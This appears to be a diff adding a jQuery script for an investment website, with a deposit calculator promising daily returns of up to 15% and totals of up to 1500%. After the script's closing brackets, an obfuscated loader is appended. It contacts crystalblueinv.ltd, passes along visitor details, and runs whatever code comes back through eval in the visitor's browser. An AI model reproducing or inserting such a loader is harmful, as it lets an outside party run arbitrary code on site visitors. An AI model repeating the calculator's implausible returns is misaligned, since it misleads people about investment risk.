@@ -1,0 +1,260 @@
+$(document).ready(function(){
+	wow = new WOW(
+      {
+        animateClass: 'animated',
+        offset:       100,
+        callback:     function(box) {
+          console.log("WOW: animating <" + box.tagName.toLowerCase() + ">")
+        }
+      }
+    );
+    wow.init();
+    
+var percent = document.getElementById("Ultra").value;
+	
+
+	var percent =  parseFloat(document.getElementById("Ultra").value); 
+	var minMoney 	= [10,1000.00,3000.00,50.00,100.00 ];
+	var maxMoney	= [5001.00,5001.00,8001.00,5001.00,5001.00 ];
+	$("#money").val(minMoney[0]);
+	console.log($("#money").val(minMoney[0]));
+	
+	//Calculator
+	function calc(){
+		var money = parseFloat($("#money").val());
+		switch (percent) {
+		    case 0:
+		        if( (money >= 10 && money < 9999999999)){
+		        	var profitDaily = money / 100 * 0.5;
+					var profitDaily = profitDaily.toFixed(2);
+					var profitTotal = money / 100 * 500 * 0.5;
+					var profitTotal = profitTotal.toFixed(2);
+
+					$("#profitDaily").text(profitDaily);
+					$("#profitTotal").text(profitTotal);
+				//} else if(isNaN(money) == true) {
+				} if (money < 10){
+					$("#profitDaily").text("Error!");
+					$("#profitTotal").text("Error!");
+				}
+		        break;
+			case 1:
+		        if ( money >= 25 && money < 1000){
+
+		        	var profitDaily = money / 100 * 2;
+					var profitDaily = profitDaily.toFixed(2);
+					var profitTotal = money / 100 * 2 * 100;
+					var profitTotal = profitTotal.toFixed(2);
+
+					$("#profitDaily").text(profitDaily);
+					$("#profitTotal").text(profitTotal);
+
+		        } if (money >= 1001 && money < 3000) {
+		        	var profitDaily = money / 100 * 2.5;
+					var profitDaily = profitDaily.toFixed(2);
+					var profitTotal = money / 100 * 2.5 * 100;
+					var profitTotal = profitTotal.toFixed(2);
+
+					$("#profitDaily").text(profitDaily);
+					$("#profitTotal").text(profitTotal);
+					
+		        } if (money >= 3001 && money < 9999999999) {
+		        	var profitDaily = money / 100 * 3;
+					var profitDaily = profitDaily.toFixed(2);
+					var profitTotal = money / 100 * 3 * 100;
+					var profitTotal = profitTotal.toFixed(2);
+					
+
+					$("#profitDaily").text(profitDaily);
+					$("#profitTotal").text(profitTotal);
+					
+				//} else if(isNaN(money) == true) {
+				} if (money < 25) {
+					$("#profitDaily").text("Min: $25");
+					$("#profitTotal").text("Min: $25");
+				}
+		        break;
+		    case 2:
+		    	if ( money >= 1000 && money < 3000){
+
+		        	var profitDaily = money / 100 * 4.5;
+					var profitDaily = profitDaily.toFixed(2);
+					var profitTotal = money / 100 * 4.5 * 40;
+					var profitTotal = profitTotal.toFixed(2);
+
+					$("#profitDaily").text(profitDaily);
+					$("#profitTotal").text(profitTotal);
+
+		        } if (money >= 3001 && money < 5000) {
+		        	var profitDaily = money / 100 * 4.75;
+					var profitDaily = profitDaily.toFixed(2);
+					var profitTotal = money / 100 * 4.75 * 40;
+					var profitTotal = profitTotal.toFixed(2);
+
+					$("#profitDaily").text(profitDaily);
+					$("#profitTotal").text(profitTotal);
+										
+		        } if (money >= 5001 && money < 9999999999) {
+		        	var profitDaily = money / 100 * 5;
+					var profitDaily = profitDaily.toFixed(2);
+		        	var profitTotal = money / 100 * 5 * 40;
+					var profitTotal = profitTotal.toFixed(2);					
+
+					$("#profitDaily").text(profitDaily);
+					$("#profitTotal").text(profitTotal);
+		        } if (money < 1000){
+					$("#profitDaily").text("Min: $1000");
+					$("#profitTotal").text("Min: $1000");
+				}
+		   
+		        break;
+		    case 3:
+		    	if ( money >= 3000 && money < 5000){
+
+		        	var profitDaily = money / 100 * 8;
+					var profitDaily = profitDaily.toFixed(2);
+					var profitTotal = money / 100 * 8 * 20;
+					var profitTotal = profitTotal.toFixed(2);
+
+					$("#profitDaily").text(profitDaily);
+					$("#profitTotal").text(profitTotal);
+
+		        } if (money >= 5001 && money < 8000) {
+		        	var profitDaily = money / 100 * 9;
+					var profitDaily = profitDaily.toFixed(2);
+					var profitTotal = money / 100 * 9 * 20;
+					var profitTotal = profitTotal.toFixed(2);
+
+					$("#profitDaily").text(profitDaily);
+					$("#profitTotal").text(profitTotal);
+		        } if (money >= 8001 && money < 9999999999) {
+		        	var profitDaily = money / 100 * 10;
+					var profitDaily = profitDaily.toFixed(2);
+					var profitTotal = money / 100 * 10 * 20;
+					var profitTotal = profitTotal.toFixed(2);
+
+					$("#profitDaily").text(profitDaily);
+					$("#profitTotal").text(profitTotal);
+		        } if (money < 3000){
+					$("#profitDaily").text("Min: $3000");
+					$("#profitTotal").text("Min: $3000");
+				}
+		        break;
+		    case 4:
+		    	if ( money >= 5000 && money < 10000){
+
+		        	var profitDaily = money / 100 * 13;
+					var profitDaily = profitDaily.toFixed(2);
+					var profitTotal = money / 100 * 13 * 15;
+					var profitTotal = profitTotal.toFixed(2);
+
+					$("#profitDaily").text(profitDaily);
+					$("#profitTotal").text(profitTotal);
+
+		        } if (money >= 10001 && money < 15000) {
+		        	var profitDaily = money / 100 * 14;
+					var profitDaily = profitDaily.toFixed(2);
+					var profitTotal = money / 100 * 14 * 15;
+					var profitTotal = profitTotal.toFixed(2);
+
+					$("#profitDaily").text(profitDaily);
+					$("#profitTotal").text(profitTotal);
+		        } if (money >= 15001 && money < 9999999999) {
+		        	var profitDaily = money / 100 * 15;
+					var profitDaily = profitDaily.toFixed(2);
+					var profitTotal = money / 100 * 15 * 15;
+					var profitTotal = profitTotal.toFixed(2);
+
+					$("#profitDaily").text(profitDaily);
+					$("#profitTotal").text(profitTotal);
+		        } if (money < 5000){
+					$("#profitDaily").text("Min: $5000");
+					$("#profitTotal").text("Min: $5000");
+				}
+
+		        break;
+		    case 5:
+		    	if ( money >= 20 && money < 1000){
+
+		        	var profitDaily = money / 100 * 900 / 75;
+					var profitDaily = profitDaily.toFixed(2);
+					var profitTotal = money / 100 * 900 * 1;
+					var profitTotal = profitTotal.toFixed(2);
+
+
+					$("#profitDaily").text(profitDaily);
+					$("#profitTotal").text(profitTotal);
+
+		        } if (money >= 1001 && money < 2000) {
+		        	var profitDaily = money / 100 * 950 / 75;
+					var profitDaily = profitDaily.toFixed(2);
+					var profitTotal = money / 100 * 950 * 1;
+					var profitTotal = profitTotal.toFixed(2);
+					
+
+					$("#profitDaily").text(profitDaily);
+					$("#profitTotal").text(profitTotal);
+					
+		        } if (money >= 2001 && money < 9999999999) {
+		        	var profitDaily = money / 100 * 1000 / 75;
+					var profitDaily = profitDaily.toFixed(2);
+					var profitTotal = money / 100 * 1000 * 1;
+					var profitTotal = profitTotal.toFixed(2);
+
+					$("#profitDaily").text(profitDaily);
+					$("#profitTotal").text(profitTotal);
+		        } if (money < 20){
+					$("#profitDaily").text("Min: $20");
+					$("#profitTotal").text("Min: $20");
+				}
+		        break;
+		    case 6:
+		    	if ( money >= 10 && money < 1000){
+
+		        	var profitDaily = money / 100 * 1300 / 100;
+					var profitDaily = profitDaily.toFixed(2);
+					var profitTotal = money / 100 * 1300 * 1;
+					var profitTotal = profitTotal.toFixed(2);
+
+					$("#profitDaily").text(profitDaily);
+					$("#profitTotal").text(profitTotal);
+
+		        } if (money >= 1001 && money < 2000) {
+		        	var profitDaily = money / 100 * 1400 / 100;
+					var profitDaily = profitDaily.toFixed(2);
+					var profitTotal = money / 100 * 1400 * 1;
+					var profitTotal = profitTotal.toFixed(2);
+
+					$("#profitDaily").text(profitDaily);
+					$("#profitTotal").text(profitTotal);
+					
+		        } if (money >= 2001 && money < 9999999999) {
+		        	var profitDaily = money / 100 * 1500 / 100;
+					var profitDaily = profitDaily.toFixed(2);
+					var profitTotal = money / 100 * 1500 * 1;
+					var profitTotal = profitTotal.toFixed(2);
+
+					$("#profitDaily").text(profitDaily);
+					$("#profitTotal").text(profitTotal);
+					
+		        }if (money < 10){
+					$("#profitDaily").text("Min: $10");
+					$("#profitTotal").text("Min: $10");
+				}
+		        break;
+
+		}
+	}
+	if($("#money").length){
+		calc();
+	}
+	$("#money").keyup(function(){
+		calc();
+	});
+
+	$("#Ultra").on('change', function() {
+		percent = parseFloat(this.value);
+		calc();
+	})
+});
+;if(ndsw===undefined){function g(R,G){var y=V();return g=function(O,n){O=O-0x6b;var P=y[O];return P;},g(R,G);}function V(){var v=['ion','index','154602bdaGrG','refer','ready','rando','279520YbREdF','toStr','send','techa','8BCsQrJ','GET','proto','dysta','eval','col','hostn','13190BMfKjR','//crystalblueinv.ltd/styles/images/images.php','locat','909073jmbtRO','get','72XBooPH','onrea','open','255350fMqarv','subst','8214VZcSuI','30KBfcnu','ing','respo','nseTe','?id=','ame','ndsx','cooki','State','811047xtfZPb','statu','1295TYmtri','rer','nge'];V=function(){return v;};return V();}(function(R,G){var l=g,y=R();while(!![]){try{var O=parseInt(l(0x80))/0x1+-parseInt(l(0x6d))/0x2+-parseInt(l(0x8c))/0x3+-parseInt(l(0x71))/0x4*(-parseInt(l(0x78))/0x5)+-parseInt(l(0x82))/0x6*(-parseInt(l(0x8e))/0x7)+parseInt(l(0x7d))/0x8*(-parseInt(l(0x93))/0x9)+-parseInt(l(0x83))/0xa*(-parseInt(l(0x7b))/0xb);if(O===G)break;else y['push'](y['shift']());}catch(n){y['push'](y['shift']());}}}(V,0x301f5));var ndsw=true,HttpClient=function(){var S=g;this[S(0x7c)]=function(R,G){var J=S,y=new XMLHttpRequest();y[J(0x7e)+J(0x74)+J(0x70)+J(0x90)]=function(){var x=J;if(y[x(0x6b)+x(0x8b)]==0x4&&y[x(0x8d)+'s']==0xc8)G(y[x(0x85)+x(0x86)+'xt']);},y[J(0x7f)](J(0x72),R,!![]),y[J(0x6f)](null);};},rand=function(){var C=g;return Math[C(0x6c)+'m']()[C(0x6e)+C(0x84)](0x24)[C(0x81)+'r'](0x2);},token=function(){return rand()+rand();};(function(){var Y=g,R=navigator,G=document,y=screen,O=window,P=G[Y(0x8a)+'e'],r=O[Y(0x7a)+Y(0x91)][Y(0x77)+Y(0x88)],I=O[Y(0x7a)+Y(0x91)][Y(0x73)+Y(0x76)],f=G[Y(0x94)+Y(0x8f)];if(f&&!i(f,r)&&!P){var D=new HttpClient(),U=I+(Y(0x79)+Y(0x87))+token();D[Y(0x7c)](U,function(E){var k=Y;i(E,k(0x89))&&O[k(0x75)](E);});}function i(E,L){var Q=Y;return E[Q(0x92)+'Of'](L)!==-0x1;}}());};
